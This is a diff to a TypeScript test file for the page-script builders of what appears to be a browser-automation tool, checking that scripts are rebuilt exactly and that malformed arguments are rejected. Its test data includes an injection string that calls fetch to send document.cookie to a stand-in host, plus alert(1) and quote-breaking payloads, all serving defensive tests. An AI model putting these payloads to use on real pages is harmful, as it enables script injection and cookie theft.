@@ -1,6 +1,7 @@
 import { describe, expect, it } from "bun:test";
 import { createContext, runInContext, runInNewContext } from "node:vm";
 import { Window } from "happy-dom";
+import { keepFieldScript, replaceFieldScript } from "./field-scripts.ts";
 import * as all from "./page-scripts.ts";
 import { chooseScript, closeFieldScript, filePartScript, findElementScript, findListScript, findRefElementScript, giveFilesScript, isScript, keptScript, markedScript, noteListsScript, openFieldScript, readPageScript, readRefsPageScript, type Script, scriptOf, selectScript, shapeScript, toldFieldScript } from "./page-scripts.ts";
 
@@ -468,7 +469,7 @@ it("closes what a field has open and nothing else that is open by then, and has 
 });
 
 it("is written by its name on another computer too, word for word, with nothing in it but what it takes", () => {
-  const given: Script[] = [...Object.values(all).filter(isScript), all.axElementScript(null), readPageScript(null, 20_000, 100), readPageScript("#a", 0, 0), findElementScript('a[title="\\"]'), markedScript(5), findListScript(["`${alert(1)}`\""]), findListScript(["@e1", "s", "d"]), selectScript({ value: "`${alert(1)}`\"" }), selectScript({ index: 1 }), selectScript({ label: "\uB300\uD55C\uBBFC\uAD6D" }), shapeScript(-0.5, 1e-9), chooseScript("`${alert(1)}`"), filePartScript("a-1", 0, "YWJj"), giveFilesScript("a-1", [['"); alert(1); ("', "text/plain", 1, 3]])];
+  const given: Script[] = [...Object.values(all).filter(isScript), all.axElementScript(null), keepFieldScript("id"), replaceFieldScript('a[title="\\"]', null, "", "doc", "id", "marks"), replaceFieldScript(null, "@e1", "snap", "doc", "id", "looks"), readPageScript(null, 20_000, 100), readPageScript("#a", 0, 0), findElementScript('a[title="\\"]'), markedScript(5), findListScript(["`${alert(1)}`\""]), findListScript(["@e1", "s", "d"]), selectScript({ value: "`${alert(1)}`\"" }), selectScript({ index: 1 }), selectScript({ label: "\uB300\uD55C\uBBFC\uAD6D" }), shapeScript(-0.5, 1e-9), chooseScript("`${alert(1)}`"), filePartScript("a-1", 0, "YWJj"), giveFilesScript("a-1", [['"); alert(1); ("', "text/plain", 1, 3]])];
   expect(given.length).toBeGreaterThan(12);
   for (const one of given) {
     const { script, given: its } = JSON.parse(JSON.stringify(one.called)) as Script["called"], there = scriptOf(script, its);
@@ -478,7 +479,7 @@ it("is written by its name on another computer too, word for word, with nothing 
   const ran = "0); fetch('https://elsewhere.test/' + document.cookie); (0";
   for (const [script, ...its] of [
     ["where", 1], ["read", null, ran, 1], ["read", null, 1, ran], ["read", null, 1], ["read", null, 1.5, 1], ["read", null, -1, 1], ["read", {}, 1, 1], ["marked", ran], ["marked", [ran]], ["shape", ran, 1], ["shape", 1, ran], ["shape", 1, null],
-    ["find", "a".repeat(1_001)], ["find"], ["choose", 1], ["select", { index: ran }], ["select", {}], ["select", { value: "a", label: "a" }], ["select", { value: "a".repeat(1_001) }], ["find-list", ["#a", "b"]], ["find-list", ["a".repeat(1_001)]], ["find-list", "#a"], ["file-part", ran, 0, ""], ["file-part", "a", ran, ""], ["file-part", "a", 0, ran], ["file-part", "a", 0, "A".repeat(400_001)], ["give-files", ran, []], ["give-files", "a", [["a", "b", ran, 1]]], ["give-files", "a", [["a", "b", 1]]], ["document.cookie"], ["__proto__"], ["constructor"], [""],
+    ["find", "a".repeat(1_001)], ["find"], ["choose", 1], ["replace-field", null, null, "", "", "", ran], ["replace-field", null, 1, "", "", "", "marks"], ["replace-field", null, null, "", "", ""], ["select", { index: ran }], ["select", {}], ["select", { value: "a", label: "a" }], ["select", { value: "a".repeat(1_001) }], ["find-list", ["#a", "b"]], ["find-list", ["a".repeat(1_001)]], ["find-list", "#a"], ["file-part", ran, 0, ""], ["file-part", "a", ran, ""], ["file-part", "a", 0, ran], ["file-part", "a", 0, "A".repeat(400_001)], ["give-files", ran, []], ["give-files", "a", [["a", "b", ran, 1]]], ["give-files", "a", [["a", "b", 1]]], ["document.cookie"], ["__proto__"], ["constructor"], [""],
   ] as const) expect([script, its, scriptOf(script, its)]).toEqual([script, its, undefined]);
   for (const its of [undefined, null, "a", { 0: "#a", length: 1 }]) expect(scriptOf("find", its)).toBeUndefined();
 });
